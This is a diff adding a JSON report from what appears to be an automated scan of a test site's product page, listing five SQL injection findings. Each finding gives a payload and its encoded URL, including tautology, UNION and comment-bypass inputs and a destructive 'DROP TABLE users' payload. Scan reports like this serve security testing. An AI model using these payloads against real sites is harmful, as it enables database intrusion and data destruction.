@@ -1,0 +1,58 @@
+{
+  "target": "http://testphp.vulnweb.com/listproducts.php?cat=1",
+  "scan_time": "2025-08-15T23:43:09.361147",
+  "total_vulnerabilities": 5,
+  "severity_breakdown": {
+    "CRITICAL": 5,
+    "HIGH": 0,
+    "MEDIUM": 0,
+    "LOW": 0
+  },
+  "findings": [
+    {
+      "type": "SQL Injection",
+      "severity": "CRITICAL",
+      "description": "SQL injection vulnerability in parameter 'cat' - Error: sql syntax",
+      "payload": "' OR '1'='1",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=1%27%20OR%20%271%27%3D%271",
+      "parameter": "cat",
+      "timestamp": "2025-08-15T23:43:14.428809"
+    },
+    {
+      "type": "SQL Injection",
+      "severity": "CRITICAL",
+      "description": "SQL injection vulnerability in parameter 'cat' - Error: sql syntax",
+      "payload": "' UNION SELECT NULL--",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=1%27%20UNION%20SELECT%20NULL--",
+      "parameter": "cat",
+      "timestamp": "2025-08-15T23:43:15.176572"
+    },
+    {
+      "type": "SQL Injection",
+      "severity": "CRITICAL",
+      "description": "SQL injection vulnerability in parameter 'cat' - Error: sql syntax",
+      "payload": "'; DROP TABLE users--",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=1%27%3B%20DROP%20TABLE%20users--",
+      "parameter": "cat",
+      "timestamp": "2025-08-15T23:43:15.936212"
+    },
+    {
+      "type": "SQL Injection",
+      "severity": "CRITICAL",
+      "description": "SQL injection vulnerability in parameter 'cat' - Error: sql syntax",
+      "payload": "' OR 1=1#",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=1%27%20OR%201%3D1%23",
+      "parameter": "cat",
+      "timestamp": "2025-08-15T23:43:16.714765"
+    },
+    {
+      "type": "SQL Injection",
+      "severity": "CRITICAL",
+      "description": "SQL injection vulnerability in parameter 'cat' - Error: sql syntax",
+      "payload": "admin'--",
+      "url": "http://testphp.vulnweb.com/listproducts.php?cat=1admin%27--",
+      "parameter": "cat",
+      "timestamp": "2025-08-15T23:43:17.471570"
+    }
+  ]
+}
